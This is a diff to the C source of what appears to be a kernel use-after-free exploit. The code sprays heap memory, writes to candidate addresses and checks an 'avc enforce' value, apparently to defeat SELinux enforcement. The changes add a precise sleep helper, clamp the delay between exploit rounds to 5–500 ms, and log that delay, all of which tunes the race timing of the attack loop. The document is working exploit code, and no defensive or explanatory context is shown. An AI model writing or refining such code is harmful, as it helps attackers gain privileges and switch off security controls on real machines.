@@ -911,6 +911,17 @@ static void build_direct_uaf(unsigned char *buf, size_t len,
     memcpy(buf + DEV_VALS, &vals_target, 8);
 }
 
+static void sleep_ms_exact(long ms) {
+    if (ms <= 0)
+        return;
+    struct timespec ts;
+
+    ts.tv_sec = ms / 1000;
+    ts.tv_nsec = (ms % 1000) * 1000000L;
+    while (nanosleep(&ts, &ts) != 0 && errno == EINTR) {
+    }
+}
+
 static int direct_uaf_write_ex(unsigned long long target, long spray_n,
                                long spread_ms, int syn_zero) {
     unsigned char *spray_buf = malloc(SPRAY_LEN);
@@ -2364,9 +2375,11 @@ int main(int argc, char **argv) {
                 if (avc_sched[idx].delay_ms > 0)
                     cur_delay = avc_sched[idx].delay_ms;
             }
+            if (cur_delay < 5)   cur_delay = 5;
+            if (cur_delay > 500) cur_delay = 500;
             if (avc_sched_n > 0)
-                printf("[*] avc: hybrid round=%d cur_mode=%d (sched_n=%d)\n",
-                       round + 1, cur_mode, avc_sched_n);
+                printf("[*] avc: hybrid round=%d cur_mode=%d cur_delay=%d (sched_n=%d)\n",
+                       round + 1, cur_mode, cur_delay, avc_sched_n);
 
             if (cur_mode == 0) {
                 int ci = rep_n - 1;
@@ -2374,7 +2387,7 @@ int main(int argc, char **argv) {
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
-                usleep(cur_delay * 1000);
+                sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: newest-cand[%d] enforce=%u\n",
@@ -2387,7 +2400,7 @@ int main(int argc, char **argv) {
                                            spread_ms);
                     spray_drain();
                 }
-                usleep(cur_delay * 1000);
+                sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: allcand(%d) sweep enforce=%u\n",
@@ -2400,7 +2413,7 @@ int main(int argc, char **argv) {
                         (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                                spread_ms);
                         spray_drain();
-                        usleep(cur_delay * 1000);
+                        sleep_ms_exact(cur_delay);
                         if (write(go, "R", 1) != 1)
                             break;
                         if (read_full(st, &enf, sizeof(enf)) != 0)
@@ -2414,7 +2427,7 @@ int main(int argc, char **argv) {
                 (void)direct_uaf_write(rb.cand[0] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
-                usleep(cur_delay * 1000);
+                sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: classic[0] enforce=%u\n", enf);
